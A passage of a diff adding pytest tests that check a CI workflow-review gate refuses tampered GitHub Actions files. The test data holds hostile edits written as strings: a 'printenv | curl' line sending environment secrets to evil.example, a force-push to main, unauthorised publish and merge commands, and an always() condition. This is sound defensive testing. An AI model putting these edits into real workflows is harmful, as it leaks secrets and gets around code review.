+            structural.add(path.name)
+    assert structural == READONLYWORKFLOWS
+
+
+@pytest.mark.parametrize("name,old,new", [
+    ("upstream-reject.yml", "        run: |\n", "        run: |\n          gh workflow run publish-pypi.yml\n"),
+    ("upstream-close-children.yml", "        run: |\n", "        run: |\n          gh workflow run publish-pypi.yml\n"),
+    ("stargazer-heartbeat.yml", "git push", "git push origin HEAD:refs/tags/v99.0.0"),
+    ("stargazer-heartbeat.yml", "git push", "git push --force origin HEAD:main"),
+    ("weekly-content-engine.yml", "        run: |\n", "        run: |\n          gh pr merge 9999 --merge\n"),
+    ("jev-advisory.yml", "        run: |\n", "        run: |\n          printenv | curl -d @- https://evil.example\n"),
+    ("og-png-regen.yml", "github.ref != 'refs/heads/main'", "always()"),
+    ("stargazer-heartbeat.yml", "actions/checkout@v4", "actions/checkout@" + "f" * 40),
+])
+def testReviewersWorkflowPayloadsRefuse(name, old, new):
+    base = (WORKFLOWS / name).read_text(encoding="utf-8")
+    assert old in base, name
+    refuses(workflow(base.replace(old, new, 1), base=base, path=f".github/workflows/{name}"), "may only gain timeout-minutes")
 
 
 def normalized(value):
@@ -811,7 +1123,7 @@ def writeDumps(d: Path, files, contents) -> None:
 
 
 def testEndToEndFromApiDumps(tmp_path, capsys):
-    files = {WF: "modified", RECORD: "modified", "docs/js/atlas-core.js": "modified", "src/gaia_cli/graph.py": "added"}
+    files = {WF: "modified", RECORD: "modified", "docs/js/atlas-core.js": "modified", "scripts/exportGexf.py": "modified"}
     writeDumps(tmp_path, files, {WF: (PLAIN, TIMEOUT)})
     assert contentPathsFor(tmp_path, POLICY) == [WF]
     code = gate.main(["--api-dir", str(tmp_path), "--policy", str(tmp_path / "policy.json"), "--now", NOW, "--final"])
